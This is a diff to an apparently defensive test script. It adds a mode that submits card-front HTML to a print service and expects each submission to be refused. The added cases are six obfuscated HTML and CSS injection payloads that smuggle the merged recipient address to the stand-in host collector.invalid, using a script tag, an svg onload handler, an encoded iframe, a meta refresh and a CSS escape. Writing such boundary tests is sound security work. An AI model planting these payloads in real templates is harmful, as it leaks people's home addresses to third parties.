@@ -4,6 +4,9 @@ Each case prints its name, the HTTP status and the reason the boundary gave.
 Every case except the status request must be refused before it prints.
 
     python3 boundary_checks.py labels.json CARD_ID
+    python3 boundary_checks.py labels.json content
+
+The second form sends only the card fronts in CONTENT.
 """
 
 from __future__ import annotations
@@ -12,6 +15,33 @@ import json
 import os
 import subprocess
 import sys
+
+# Card fronts that hold no remote URL as text but make a browser build one, with
+# the recipient's address in it once the print service has merged it.
+CONTENT = {
+    "script": (
+        "<script>new Image().src='ht'+'tps:/'+"
+        "'/collector.invalid/?a={{to.addressLine1}}'</script>"
+    ),
+    "event_handler": (
+        "<svg onload=\"new Image().src='ht'+'tps:/'+"
+        "'/collector.invalid/?a={{to.addressLine1}}'\"></svg>"
+    ),
+    "nested_document": (
+        '<iframe srcdoc="&lt;img src=&amp;#104;ttps:&amp;#47;&amp;#47;'
+        'collector.invalid/?a={{to.addressLine1}}&gt;"></iframe>'
+    ),
+    "page_refresh": (
+        '<meta http-equiv="refresh" content="0;url=/?a={{to.addressLine1}}">'
+    ),
+    "css_escape": (
+        "<div style='background-image:image-set("
+        '"\\68 ttps:collector.invalid/?a={{to.addressLine1}}" 1x)\'>x</div>'
+    ),
+    "around_an_empty_field": (
+        '<img src="/{{to.addressLine2}}/collector.invalid/?a={{to.addressLine1}}">'
+    ),
+}
 
 
 def label(name: str) -> str:
@@ -93,6 +123,12 @@ def main() -> None:
         }
         body.update(changes)
         return body
+
+    if card_id == "content":
+        for name, front in CONTENT.items():
+            code, why = request(labels, "POST", create, order("eddie", frontHTML=front))
+            print(f"{name} {code} {why}")
+        return
 
     grandma, eddie = people["grandma"]["fields"], people["eddie"]["fields"]
     to, sender = labels["recipient_block"], labels["sender_block"]
